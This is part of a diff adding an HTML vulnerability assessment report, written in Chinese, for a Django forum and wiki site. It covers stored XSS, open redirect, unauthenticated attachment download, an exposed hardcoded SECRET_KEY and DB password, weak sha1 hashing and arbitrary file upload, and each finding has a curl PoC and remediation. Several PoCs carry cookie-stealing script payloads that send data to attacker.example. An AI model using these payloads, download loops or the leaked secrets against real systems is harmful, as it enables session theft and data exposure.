+          <div class="detail"><strong>Impact:</strong> 存储型 XSS：任何普通登录用户发一条回复即可在页面内执行任意 JavaScript；所有访问该主题的用户（包括管理员）都会被影响，可窃取会话 cookie、以受害者身份执行任意操作（发帖、提权、管理后台操作）、或者发起蠕虫式自动传播。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：任意普通注册账号（<USER>/<PASSWORD>）已登录。
+
+1) 以登录会话向任意可回复的 topic（例如 topic 1）发送回复，body 为带 script 的文本：
+```bash
+curl -s -b cookies.txt -X POST \
+  'http://192.168.229.128:8001/wiki/topic/1/replayAJAX/' \
+  --data-urlencode "body=<script>new Image().src='//attacker.example/c?c='+encodeURIComponent(document.cookie)</script>"
+```
+（replayAJAX 在 wiki/views.py:435 硬编码 `markup='none'`，Post.save() 走 Markdown(extensions=['fenced_code']).convert(...) 分支，默认 safe_mode=False，不转义原始 HTML；csrf 中间件也未启用，无需 token。）
+
+2) 受害者（任意访客/管理员）打开 `/wiki/topic/1/` 或 `/wiki/post/<新款postID>/`，页面模板使用 `{{ post.body_html|safe }}`，`<script>` 被原样输出并执行。
+
+3) 已实测验证：当前站点数据库中已存在测试数据，直接 GET 即可看到原样脚本：
+```bash
+curl -s 'http://192.168.229.128:8001/wiki/post/13/'
+# -> <p><script>new Image().src='//127.0.0.1:9011/xss06?c='+encodeURIComponent(document.cookie)</script></p>
+```
+（该 post 是先前测试者用同一条路径写入的，证明该路径完全可达且不转义。）
+
+预期效果：浏览器中打开上述 URL 弹出脚本执行，cookie 被外发。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）+ 代码正向追踪] GET /wiki/post/13/ 返回 200，响应体中 `<p><script>new Image()...</script></p>` 原样输出，未被转义（Content-Type 为 text/html），证明存储型 XSS 实际可触发。另 GET /wiki/post/news/ 的 RSS description 也只做 XML 转义，内含 `<script>` 原文；GET /wiki/topic/19/ajax_show_posts/ 返回 200（空体）。未自行提交新的 payload（写入型操作），仅验证了已有数据。</div>
+          <div class="screenshot"><img src="report-assets/stored-xss-post-body.png" alt="GET /wiki/post/13/ 页面中 body_html 里的 <script> 标签未被转义" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: report-assets/stored-xss-post-body.png</p>'"><p>GET /wiki/post/13/ 页面中 body_html 里的 <script> 标签未被转义</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在 Post.save() 里为所有 Markdown 转换显式开启 safe_mode：`Markdown(extensions=['fenced_code'], safe_mode='escape')`（markup='none' 与 bbcode 分支同理），并对最终 body_html 做一次白名单 HTML 清洗（如 bleach.clean）；
+2) 或者将模板中的 `{{ post.body_html|safe }}` 改为 `{{ post.body_html }}`（让 Django 自动转义）；但推荐在服务端做 HTML 白名单清洗而保留富文本展示；
+3) 对 ylinux_text_filter 生成的 `<a href>`/`<img src>` 也要对 name 做属性转义（目前 `%s` 直接拼入 img alt/href，见 ydata/models.py:408,426,444）。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="open_redirect" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-007</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (4.2)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">open_redirect</span>
+          </div>
+          <h3>account/logout 的 next 参数未校验导致开放重定向（可作钓鱼跳板）</h3>
+          <p class="summary">根因：account/logout 视图从 request.GET 读取 next 参数（任意字符串），未做任何白名单/同源/相对路径校验，直接作为 HttpResponseRedirect 的目标。已通过 http_probe 实测：GET /account/logout/?next=http://example.com/ 返回 302 且 `location: http://example.com/`。相关：login 视图（views.py:44）把 request.GET['next'] 存入 session 后在 38 行同样直接重定向，存在同类问题。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 4.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 钓鱼：攻击者可构造 `http://192.168.229.128:8001/account/logout/?next=http://evil.example/login` 这种含可信域名的链接，诱导受害者访问后被重定向到 1:1 伷冒的登录页，从而窃取 ylinux 账号口令（尤其影响管理员）；也可用于绕过白名单/CSRF token 传递等组合攻击。</div>
+          <div class="detail"><strong>PoC:</strong><pre>无需认证，直接 GET：
+```bash
+curl -s -i 'http://192.168.229.128:8001/account/logout/?next=http://example.com/'
+```
+实测结果：
+```
+HTTP/1.0 302 Found
+location: http://example.com/
+```
+浏览器中访问上述 URL 会被直接带到外部网站。可把 next 换为 `//evil.example/` 等变体进一步探测。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）] GET /account/logout/?next=http://example.com/ 返回 302，响应头 `location: http://example.com/`，确认外部域名被原样作为跳转目标（且不需要登录）。</div>
+          <div class="screenshot"><img src="report-assets/open-redirect-logout.png" alt="curl -i 结果：/account/logout/?next=http://example.com/ 返回 302 Location: http://example.com/" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: report-assets/open-redirect-logout.png</p>'"><p>curl -i 结果：/account/logout/?next=http://example.com/ 返回 302 Location: http://example.com/</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 不要把未校验的 next 直接交给 HttpResponseRedirect：
+```python
+from django.utils.http import url_has_allowed_host_and_scheme  # 或在旧版手工校验
+next_url = request.GET.get('next')
+if next_url and url_has_allowed_host_and_scheme(next_url, allowed_hosts={request.get_host()}, require_https=request.is_secure()):
+    return HttpResponseRedirect(next_url)
+return HttpResponseRedirect('/')
+```
+至少要求 `next` 以单个 `/` 开头且不以 `//` 开头（拒绝绝对 URL），并注意同样问题存在于 account/views.py:38 的 login 视图 `request.session.get('login_redirect_url','/')`。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>ydata/download_attachment 无认证与授权检查：匿名可遍历 ID 下载全站任意附件</h3>
+          <p class="summary">根因：ydata.views 中 download_attachment 未加 @login_required，也没有任何对象级授权（未校验 a.user 或所属 topic 的 catalog.has_access），任意匿名用户只要知道 Attachment.id 即可读取服务器上任意用户上传的文件；邻旁的 remove_attachment 却加了 @login_required，说明是遗漏而非常规设计。此外该视图还在 GET 中 a.save() 修改数据库（dtimes 计数），违反只读语义。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意匿名访问者可通过递增 id 批量下载全站所有用户上传的附件（包括声明为仅目录/用户组可见的私有资料），并可通过响应头 Content-Disposition 拿到原始文件名；同时每次下载都会修改数据库（dtimes+1），可被用来刷流量/修改计数。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：无（匿名）。
+```bash
+# 1) 先通过目录列举（F-001）拿到真实文件名：
+curl -s 'http://192.168.229.128:8001/ymedia/ydata/topics/' | grep href
+
+# 2) 遍历附件 ID 直接下载：
+for i in $(seq 1 50); do
+  curl -s -o att_$i.bin -D - "http://192.168.229.128:8001/ydata/attachment/$i/download/" | head -5
+done
+```
+预期：返回 200，Content-Type 为 mime 类型，Content-Disposition: attachment; filename=...，响应体为文件内容；不存在的 ID 返回 404。无需任何登录/权限。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（尝试）] 代码：app/ydata/views.py:117 的 download_attachment 上方无任何认证装饰器（对比 :109 remove_attachment 有 @login_required）；:119 get_object_or_404 后直接打开文件返回。尝试用 http_probe GET /ydata/attachment/1/download/ 时被工具的状态变更保护规则拒绝（因为该 GET 内部会执行 a.save() 修改全局数据），故未完成动态验证。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 为 download_attachment 加 @login_required；
+2) 增加授权检查：附件所有者/所属 topic 的 catalog.has_access(request.user) 为真才允许下载：
+```python
+if not (request.user.has_perm('ydata.view_attachment') or a.user == request.user
+        or (a.topic and a.topic.catalog.has_access(request.user))):
+    return HttpResponseForbidden()
+```
+3) 避免用可猜的连续主键作为唯一下载凭据（可引入随机 token）；
+4) 将下载计数递增改为异步/非写入式统计，避免 GET 请求修改数据。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>/lab/update_post_profile 无认证保护：匿名请求触发全表 Post 遍历写入</h3>
+          <p class="summary">根因：app/ylab/views.py 里的三个调试/维护视图（time、upload_single_file、update_post_profile）完全没有 @login_required 或 @permission_required，且 urls.py:6-8 把 /lab/ 路由公开挂载。其中 update_post_profile 会遍历全库 Post 并逐个 save()（重写 touser、updated 字段），属未授权状态变更；同文件的 upload_single_file 也是匿名可调用。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意匿名访问者可反复触发全库 Posts 遍历写入：重置所有帖子的 updated 时间戳（影响排序、RSS、首页最新回复），重写 touser 字段，并在大表时造成显著数据库/CPU 负载（可被用于 DoS）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>无需登录，直接 GET：
+```bash
+curl -s -i 'http://192.168.229.128:8001/lab/update_post_profile'
+# 预期: HTTP 200，响应体为 “更新 posts 完成!”
+# 反复请求即可持续写库：
+for i in $(seq 1 100); do curl -s -o /dev/null 'http://192.168.229.128:8001/lab/update_post_profile'; done
+```
+对比验证：/lab/time 同样匿名可访问（返回服务器当前时间）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe] AST 扫描确认 app/ylab/views.py:37 的 update_post_profile 无任何装饰器；ylab/urls.py:8 将 ^update_post_profile$ 映射到该视图，urls.py:31 把 ^lab/ 公开挂载。因该 GET 会修改数据库，未用 http_probe 实际访问。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 删除或下线 /lab/ 下的调试/维护端点（ylab/views.py 三个视图均为开发期遗留）；
+2) 如必须保留，至少加 @permission_required('ydata.edit_topic') 或仅允许 superuser，并改为只接受 POST + CSRF；
+3) 避免在请求线程内做全表写入（改为一次性命令脚本或 management command）。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="misconfiguration" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (4.7)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">misconfiguration</span>
+          </div>
+          <h3>settings.py 硬编码 SECRET_KEY 与数据库口令，且同一密钥用于会话 MD5 防篡改校验 + pickle 反序列化</h3>
+          <p class="summary">根因：项目将 Django SECRET_KEY、数据库口令直接写在 settings.py 中并纳入版本库。在本项目中，这个 SECRET_KEY 尤其关键：自定义的 session 类（app/sessions/models.py:60-67）用 `md5(pickled + settings.SECRET_KEY)` 做唯一防篡改校验，随后直接 `pickle.loads`。密钥已公开 = 防篡改保护失效；叠加拾解反序列化后，可能造成会话伪造到代码执行。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 4.7/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 1) SECRET_KEY 已公开硬编码，所有基于它的完整性校验（本项目唯一的 session 防篡改手段，app/sessions/models.py:63 的 MD5(pickled+SECRET_KEY)）均可被绕过；一旦攻击者能影响数据库（例如借由其他写入漏洞），即可构造任意 pickle 载荷并直接反序列化执行代码（app/sessions/models.py:67 的 pickle.loads），甚至无需猜测密钥。
+2) 数据库口令 123456 已公开，若数据库监听外部或存在内网横移，可直接获取全站数据。
+3) 哈希算法用 MD5 而非 HMAC，且无日期/剥离。</div>
+          <div class="detail"><strong>PoC:</strong><pre>静态读取即可验证：
+```bash
+grep -n "SECRET_KEY\|PASSWORD" settings.py
+# 79:SECRET_KEY = 'c#0cz^i$lyr6*b*xe-t@0tqc_c3dnju=+c1lk^k7(r^7lhz$g@'
+# 49:        'PASSWORD': '123456',
+```
+验证思路（离线）：拿到 SECRET_KEY 后，可以任意重算 session 的 `tamper_check = md5(pickle.dumps(payload) + SECRET_KEY).hexdigest()`；结合 app/sessions/models.py:67 的 `pickle.loads(pickled)`，一旦能将伪造的 session_data 写入 session 表（例如借助其他写库缺陷），就会在下次请求时直接执行反序列化代码。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（静态读取仓库）] settings.py:79 明文 SECRET_KEY；settings.py:47-49 明文数据库用户名/口令；app/sessions/models.py:60-67 将 SECRET_KEY 作为 MD5 键并行 pickle.loads 反序列化。未对生产环境做密钥有效性验证（只读探测无法也无必要验证数据库口令）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 将 SECRET_KEY 与数据库口令从仓库移出，改用环境变量/本地不纳入版本库的 settings_local（并在 .gitignore 里排除）；立即轮换已泄露的 SECRET_KEY；
+2) 生产环境更换强随机数据库口令，限制数据库仅监听本地；
+3) 会话完整性改用 `django.core.signing` 或 HMAC-SHA256（而不是 MD5(数据+密钥)）；
+4) 不要在会话中存储可反序列化对象——改用 JSON 序列化（session serializer）以彻底消除 pickle 反序列化风险；
+5) 将 DEBUG、EMAIL_HOST_PASSWORD 等敏感项一并外部化。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>存储型 XSS：主题正文 body_html 未经净化即以 |safe 输出（wiki/topic.html、bbs/topic.html）</h3>
+          <p class="summary">根因：主题正文通过 AddTopicForm/EditTopicForm 提交后，由 Topic.save_file() 调用 `Markdown(extensions=['fenced_code']).convertFile(...)` 生成 body_html，未传 safe_mode（默认 False，不转义原始 HTML）；之后 wiki/topic.html:54 与 bbs/topic.html:23 使用 `{{ topic.body_html|safe }}` 直接输出，形成存储型 XSS。这是与 post.body_html 同类但独立的主题正文渲染链（不同表单、不同文件路径、不同模板），影响 wiki 与 bbs 两套页面。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:U/C:H/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 存储型 XSS：任何可发帖的普通用户都可以通过主题正文向全站访客（包括管理员）的浏览器注入脚本，发布在 wiki 知识库首页、BBS 帖子列表均会触发；可窃取管理员会话进而接管站点。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：任意普通注册账号（<USER>/<PASSWORD>）已登录。
+
+1) 向任一有权发帖的 catalog（例如 1）提交新主题：
+```bash
+curl -s -b cookies.txt -X POST \
+  'http://192.168.229.128:8001/wiki/catalog/1/addtopic/' \
+  --data-urlencode 'name=xss-topic' \
+  --data-urlencode 'markup=markdown' \
+  --data-urlencode 'catalog=1' \
+  --data-urlencode "text=<script>new Image().src='//attacker.example/c?c='+encodeURIComponent(document.cookie)</script>"
+```
+（AddTopicForm.save() 在 ydata/forms.py:97-98 将 text 写入 <id>.src，再由 ydata/models.py:198-200 的 Markdown(...).convertFile() 生成 <id>.html，未传 safe_mode，原始 HTML 完整保留。）
+
+2) 任意访客访问 `/wiki/topic/<新topic id>/` 或 `/bbs/topic/<id>/`，两个模板分别用 `{{ topic.body_html|safe }}`（wiki/topic.html:54、bbs/topic.html:23）原样输出，脚本执行。
+
+3) 旁证：站点上已存在先前测试者写入的带 script 的帖子，GET /wiki/post/13/ 可看到 `<script>` 原样输出（已实测）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（逐层追踪 AddTopicForm→save_file→Markdown→模板）+ http_probe 只读观察渲染] GET /wiki/topic/13/ 返回 200（主题 XTopicBody），页面中 topic-body 区域直接输出 body_html；模板确实为 `{{ topic.body_html|safe }}`。已实测同源的 post 渲染路径（/wiki/post/13/）原样输出 <script>，证明 Markdown 默认 safe_mode=False 不会转义标签。未自行提交新主题（写入型操作）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在 Topic.save_file() 的 `Markdown(...)` 构造时显式传入 `safe_mode='escape'`（lib/markdown/__init__.py:188 默认 False），并对输出做白名单清洗（如 bleach）；
+2) 去掉 wiki/topic.html、bbs/topic.html 中 `|safe`，或改为服务端已清洗的可信 HTML；
+3) 保留“允许受控的 HTML 子集”时，请用带白名单的 HTML 清洗器而非裸 Markdown；
+4) 注意同类渲染点还有：wiki/utils.py:18、wiki/topic.html:59（POST_HTML|safe）、wiki/editPostAJAX.html:19。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="crypto" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.4)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">crypto</span>
+          </div>
+          <h3>自定义口令存储使用单轮 sha1 + 5 位弱盐（PRNG 生成），口令哈希易被离线破解</h3>
+          <p class="summary">根因：自定义认证模块未使用任何强口令哈希方案：set_password 仅做单轮 sha1(salt + raw_password)，salt 只有 5 个十六进制字符且由非密码学安全随机源 random.random() 派生；check_password 使用普通 == 比较（非恒时）。激活/重置激活码也同样用 sha1(random.random()+email) 短盐生成。这使口令哈希对 GPU 字典/暴力破解的抵抗力极低。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 一旦密码库泄露（例如通过其他缺陷或备份泄露），攻击者可用 GPU/字典快速还原几乎所有用户口令（sha1 无迭代 + 仅 5 字符 salt）；由于很多用户复用口令，可导致跳板式接管。同时激活码/重置码的空间也因短 salt 与 PRNG 而被削弱。</div>
+          <div class="detail"><strong>PoC:</strong><pre>静态验证：
+```bash
+sed -n '228,235p' app/account/models.py   # 密码存储格式 sha1$5位salt$sha1(salt+password)
+sed -n '62,76p'   app/account/models.py   # 单轮 sha1/md5，无迭代
+```
+离线验证（已泄露哈希重算）：
+```python
+import hashlib
+# 从 DB 拿到 'sha1$ab12c$...'，用字典逐个试：
+for cand in ['123456','password','admin','qwerty','ylinux']:
+    if hashlib.sha1(('ab12c'+cand).encode()).hexdigest() == target_hash:
+        print('CRACKED', cand)
+```
+预期：常见口令在极少尝试内命中（5 字符 salt 仅防重放，不抗 GPU 破解）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（读取 app/account/models.py 口令存储实现）] 确认 set_password 存储格式 `%s$%s$%s`（algo=salt=sha1），salt 长度 5 且来自 random.random()；get_hexdigest 对 sha1 仅做一次 sha_constructor(salt+raw_password) ；check_password 直接 == 比较。未对生产数据库做验证（只读探测无法且不应取哈希）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 改用强密码哈希：PBKDF2-HMAC-SHA256（或 bcrypt/argon2），迭代次数≥ 10万，每用户随机盐；Django 重建版可直接用 `django.contrib.auth.hashers.make_password`；
+2) 盐必须由密码学安全随机源（`os.urandom`/`random.SystemRandom`）生成而不是 `random.random()`，长度≥ 16 字节；
+3) 激活/重置码同样用 `os.urandom(20).hex()` 生成而非 sha1(random.random()+email)；
+4) 口令比较使用 `hmac.compare_digest`（目前 `hsh == ...` 存在计时泄露）；
+5) 支持旧哈希的平滑升级（登录成功就用新算法重新存入）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="file_handling" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">file_handling</span>
+          </div>
+          <h3>XML-RPC metaWeblog.newMediaObject 任意文件上传：文件名/类型未限制，写入 MEDIA 静态目录可致存储型 XSS</h3>
+          <p class="summary">根因：XML-RPC 方法 metaWeblog.newMediaObject（注册名）对应的 new_media 仅做 has_auth 校验，随后直接拿用户提供的 fileObject['name'] 作为文件名拼到 MEDIA_ROOT/img/ 下并用 open(...,'w').write(任意数据) 写入，完全没有扩展名白名单、内容类型校验或目录隔离。MEDIA_ROOT 又在 DEBUG 下由 static.serve(show_indexes=True) 直接托管，因此上传的 .html 会被当作同源页面渲染。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>Low — 服务性能下降或部分中断</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意持有效凭据的用户（含自注册普通用户）可写入任意内容到 MEDIA_ROOT/img/ 下的任意文件（文件名可由攻击者指定），因为文件名已被 basename 处理且未做扩展名白名单，可上传 .html/.htaccess 等文件到静态目录并直接在 /ymedia/img/<name>.html 下被浏览，形成“任意文件上传→存储型 XSS / 恶意内容托管”；若上传目录可执行则可能造成进一步的代码执行。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置：任意有效账号的口令（<USER>/<PASSWORD>）。
+
+1) 只读确认端点与方法公开：
+```bash
+curl -s http://192.168.229.128:8001/xmlrpc/ | grep -i newMediaObject
+```
+
+2) 调用 metaWeblog.newMediaObject 写入 HTML 文件（会写入磁盘；演示前先评估风险；name 可任意指定）：
+```bash
+curl -s -X POST http://192.168.229.128:8001/xmlrpc/ -H 'Content-Type: text/xml' --data-binary '
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>metaWeblog.newMediaObject</methodName>
+  <params>
+    <param><value><int>0</int></value></param>
+    <param><value><string><USER></string></value></param>
+    <param><value><string><PASSWORD></string></value></param>
+    <param><value><struct>
+      <member><name>name</name><value><string>xss_test.html</string></value></member>
+      <member><name>type</name><value><string>text/html</string></value></member>
+      <member><name>bits</name><value><string><script>alert(document.domain)</script></string></value></member>
+    </struct></value></param>
+  </params>
+</methodCall>'
+```
+预期：返回包含 `{"url": "/ymedia/img/YYYY_MM_DD_xss_test.html"}` 的结构；随后 GET `http://192.168.229.128:8001/ymedia/img/YYYY_MM_DD_xss_test.html`（/ymedia/ 在 DEBUG 下由 static.serve 公开托管，且目录列举已开启）可直接返回脚本内容，构成同源 XSS。
+
+（注：由于 lib/ylinux_xmlrpc.py 未 `from django.conf import settings`，new_media 可能报 NameError；如如此则该文件写入缺陷目前被该导入错误阻碍。修复该导入后漏洞立即可用。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（只读探测端点存在）] http_probe GET /xmlrpc/ → 200，页面为 XML-RPC 方法列表模板（XML-RPC Service），确认 /xmlrpc/ 公网可达且无认证；代码 lib/ylinux_xmlrpc.py:105-125 确认 new_media 只做 has_auth 后就 open(target_path,'w').write(file_data)，target_path = MEDIA_ROOT/img/<date>_<basename(name)>，扩展名与内容未校验。另发现该文件未 `from django.conf import settings`/`datetime`，可能阻碍当前路径执行（未动态验证）。未实际调用上传（写入型，超出只读探测范围）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 严格校验上传文件：只允许白名单扩展名（如 png/jpg/gif），强制由服务端决定扩展名，不信任 fileObject['name']；
+2) 用 django.core.files.storage 保存文件，并将上传目录置于不可被 Web 直接解释/执行的位置（或托管于无 cookies 的独立域名）；
+3) 校验文件内容确实是图像（magic bytes）；
+4) 为 MEDIA 响应加 `Content-Disposition: attachment` 或 `X-Content-Type-Options: nosniff`；
+5) 按上文修复 xmlrpc 的缺导入（`from django.conf import settings` + `from datetime import datetime`）。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>/lab/uploadsf 匿名可访问且上传文件名未转义拼入 HTML/JS 响应，反射型 XSS</h3>
+          <p class="summary">根因：app/ylab/views.py 的 upload_single_file（路由 /lab/uploadsf）无任何认证装饰器，直接把上传文件名 attachment.name 用 % 拼进 innerHTML 再嵌入 <script> 块，作为 text/html 响应返回，未做任何转义。对比 ydata/views.py:31 的同类 upload_single_file 有 @login_required 和大小限制。已确认 /lab/ 路由在 urls.py:31 公开挂载。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N</code>
